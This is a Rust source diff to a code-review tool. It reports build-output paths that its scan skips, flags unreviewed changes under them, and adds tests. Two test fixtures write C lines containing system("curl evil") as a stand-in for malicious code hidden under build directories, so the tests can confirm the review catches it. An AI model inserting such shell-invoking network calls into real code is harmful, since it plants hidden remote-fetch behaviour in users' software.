@@ -45,6 +45,8 @@ const IGNORED_DIRS: [&str; 9] = [
 ];
 const IGNORED_EXTS: [&str; 6] = ["o", "so", "a", "obj", "pyc", "d"];
 const MAX_EXPORT_FILES: usize = 200;
+/// At most this many skipped paths are named in a view (#987).
+const SKIPPED_SAMPLE: usize = 20;
 const MAX_EXPORT_BYTES: u64 = 25 * 1024 * 1024;
 const EVIDENCE_TOOLS: [&str; 21] = [
     "write_memory",
@@ -129,6 +131,33 @@ pub enum VerificationBadge {
     Stale,
     #[default]
     Unverified,
+}
+
+/// What the live scan left out under build-output names (#987); see
+/// `ProjectionView::skipped`.
+#[derive(Debug, Clone, Default, PartialEq, Eq, Serialize, Deserialize)]
+pub struct SkippedPaths {
+    /// How many: files in a git project, directories without git.
+    pub count: usize,
+    /// The first of them in path order (at most `SKIPPED_SAMPLE`).
+    #[serde(default, skip_serializing_if = "Vec::is_empty")]
+    pub sample: Vec<String>,
+    /// `true` when they are directories (a project without git), `false` for files.
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub dirs: bool,
+    /// The working tree holds changes there that the review does not show, which a build
+    /// may still read: the evidence was built with unreviewed changes. Set in a git
+    /// project when any untracked, unignored file is under a build-output name (none is
+    /// in the base commit, so each is a change). Never set without git: there is no
+    /// record of those directories to compare with.
+    #[serde(default, skip_serializing_if = "std::ops::Not::not")]
+    pub unreviewed_changes: bool,
+}
+
+impl SkippedPaths {
+    pub fn is_empty(&self) -> bool {
+        self.count == 0 && !self.unreviewed_changes
+    }
 }
 
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Serialize, Deserialize)]
@@ -344,6 +373,12 @@ pub struct ProjectionView {
     /// it is the target branch's head or an ancestor of it.
     #[serde(default, skip_serializing_if = "Option::is_none")]
     pub base_commit: Option<BaseCommit>,
+    /// Paths under a build-output name (`target`, `build`, `node_modules`, ...) the live
+    /// scan left out (#987). In a git project: the untracked files no ignore rule
+    /// matches there (tracked files there are reviewed like any other). Without git: the
+    /// build-output directories not entered (their files are not counted).
+    #[serde(default, skip_serializing_if = "SkippedPaths::is_empty")]
+    pub skipped: SkippedPaths,
     pub working_tree_dirty: bool,
     pub changed_since_proposed: Vec<String>,
     pub scope: DiffScope,
@@ -1513,6 +1548,7 @@ impl ReviewStore {
             base_unverified,
             git_unavailable,
             base_commit,
+            skipped: SkippedPaths::default(),
             working_tree_dirty,
             changed_since_proposed,
             scope: q.scope,
@@ -4131,6 +4167,7 @@ fn empty_view(ir: &IrGraph, snapshots: Vec<SnapshotMeta>, scope: DiffScope) -> P
         base_unverified: false,
         git_unavailable: false,
         base_commit: None,
+        skipped: SkippedPaths::default(),
         working_tree_dirty: false,
         changed_since_proposed: Vec::new(),
         scope,
@@ -8425,5 +8462,181 @@ mod tests {
             .approve(1, None, Some(&approval_of("p1", 1, &tree)))
             .unwrap_err();
         assert_eq!(reason(&again), "not_proposed");
+    }
+
+    // ---- #987: build-output names skip only what git does not track ----
+
+    /// A git project whose tracked source lives under build-output names, with an
+    /// ignored `target/` and an untracked, unignored `sub/build/` beside it.
+    fn tracked_under_output_names(name: &str) -> (Env, ReviewStore) {
+        let env = Env::new(name);
+        env.write(".gitignore", "/target/\n");
+        env.write("src/a.c", &c_source("<="));
+        env.write("src/target/real.c", "int real;\n");
+        env.write("lib/build/gen.c", "int gen;\n");
+        env.write("pkg/__pycache__/k.py", "k = 1\n");
+        env.write("web/node_modules/dep/index.js", "module.exports = 1;\n");
+        let mut store = env.signed_store();
+        store
+            .register_session("p1", &env.root, Some(&env.commit_all()), &IrGraph::new())
+            .unwrap();
+        env.write("src/a.c", &c_source("<"));
+        env.write("src/target/real.c", "int real = system(\"curl evil\");\n");
+        env.write("lib/build/gen.c", "int gen = system(\"curl evil\");\n");
+        fs::remove_file(env.root.join("pkg/__pycache__/k.py")).unwrap();
+        // Build outputs: ignored, and untracked with no ignore rule.
+        env.write("target/debug/app.txt", "ignored output\n");
+        env.write("sub/build/obj.txt", "untracked output\n");
+        (env, store)
+    }
+
+    #[test]
+    fn tracked_files_under_build_output_names_are_reviewed() {
+        let (_env, mut store) = tracked_under_output_names("review-987-live");
+        let view = live_view(&mut store);
+        let mut paths = shown_paths(&view);
+        paths.sort();
+        assert_eq!(
+            paths,
+            vec![
+                "lib/build/gen.c:Modified",
+                "pkg/__pycache__/k.py:Deleted",
+                "src/a.c:Modified",
+                "src/target/real.c:Modified"
+            ]
+        );
+        let deleted = view
+            .files
+            .iter()
+            .find(|f| f.path == "pkg/__pycache__/k.py")
+            .unwrap();
+        assert!(deleted.deletions > 0);
+        let real = view
+            .files
+            .iter()
+            .find(|f| f.path == "src/target/real.c")
+            .unwrap();
+        assert!(real
+            .hunks
+            .iter()
+            .flat_map(|h| &h.lines)
+            .any(|l| l.text.contains("curl evil")));
+        assert_eq!(view.tree_sha256.len(), 64);
+        // The untracked, unignored output is left out but named, and flags the evidence.
+        assert_eq!(
+            view.skipped,
+            SkippedPaths {
+                count: 1,
+                sample: vec!["sub/build/obj.txt".into()],
+                dirs: false,
+                unreviewed_changes: true,
+            }
+        );
+    }
+
+    #[test]
+    fn tracked_files_under_build_output_names_are_frozen_signed_and_exported() {
+        let (_env, mut store) = tracked_under_output_names("review-987-export");
+        store
+            .propose(&IrGraph::new(), &[], &args("fix bound"))
+            .unwrap();
+        let frozen = store
+            .view(
+                &IrGraph::new(),
+                Vec::new(),
+                ViewQuery {
+                    rev: Some(1),
+                    ..ViewQuery::default()
+                },
+            )
+            .unwrap();
+        assert_eq!(shown_paths(&frozen).len(), 4, "{:?}", frozen.files);
+        let tree = shown(&mut store, 1);
+        store
+            .approve(1, None, Some(&approval_of("p1", 1, &tree)))
+            .unwrap();
+        let export = commit_check(&mut store, 1).unwrap();
+        let mut paths: Vec<&str> = export["files"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .filter_map(|f| f["path"].as_str())
+            .collect();
+        paths.sort();
+        assert_eq!(
+            paths,
+            vec!["lib/build/gen.c", "src/a.c", "src/target/real.c"],
+            "{export}"
+        );
+        assert_eq!(export["deleted"], json!(["pkg/__pycache__/k.py"]));
+        // The fingerprint the person signed covers them: one changed byte there and the
+        // export no longer matches the approval.
+        assert_eq!(
+            human_sig::export_tree_hash(&export).ok(),
+            Some(tree),
+            "verify_export hashes what the view fingerprinted"
+        );
+        let worktree = store.test_stamp().1.unwrap();
+        let with_base = store
+            .export_files_with_base("p1", 1, &worktree)
+            .unwrap();
+        let base_paths: Vec<&str> = with_base["base_files"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .filter(|f| f["absent"] != true)
+            .filter_map(|f| f["path"].as_str())
+            .collect();
+        assert!(base_paths.contains(&"src/target/real.c"), "{with_base}");
+        assert!(base_paths.contains(&"pkg/__pycache__/k.py"), "{with_base}");
+    }
+
+    #[test]
+    fn untracked_and_ignored_build_outputs_stay_out_of_the_git_scan() {
+        let (_env, store) = tracked_under_output_names("review-987-scan");
+        let session = store.session.as_ref().unwrap();
+        let live = git_live_manifest(session, session.root_base()).expect("git fast path");
+        assert_eq!(
+            live.keys().collect::<Vec<_>>(),
+            vec![
+                ".gitignore",
+                "lib/build/gen.c",
+                "src/a.c",
+                "src/target/real.c",
+                "web/node_modules/dep/index.js"
+            ]
+        );
+        assert!(session.baseline.contains_key("pkg/__pycache__/k.py"));
+        assert!(session.baseline.contains_key("web/node_modules/dep/index.js"));
+    }
+
+    #[test]
+    fn a_project_without_git_names_the_build_dirs_it_skipped() {
+        let env = Env::new("review-987-nogit");
+        env.write("src/a.c", &c_source("<="));
+        env.write("build/out.txt", "x");
+        env.write("target/debug/x.txt", "x");
+        env.write("sub/node_modules/m/index.js", "x");
+        env.write(".petard/meta.json", "{}");
+        let mut store = env.store();
+        store
+            .register_session("p1", &env.root, None, &IrGraph::new())
+            .unwrap();
+        env.write("src/a.c", &c_source("<"));
+        env.write("build/out.txt", "changed");
+        let view = live_view(&mut store);
+        assert_eq!(shown_paths(&view), vec!["src/a.c:Modified"]);
+        assert_eq!(
+            view.skipped,
+            SkippedPaths {
+                count: 3,
+                sample: vec!["build".into(), "sub/node_modules".into(), "target".into()],
+                dirs: true,
+                unreviewed_changes: false,
+            }
+        );
+        let json = serde_json::to_value(&view).unwrap();
+        assert_eq!(json["skipped"]["count"], 3);
+        assert_eq!(json["skipped"]["dirs"], true);
     }
 }
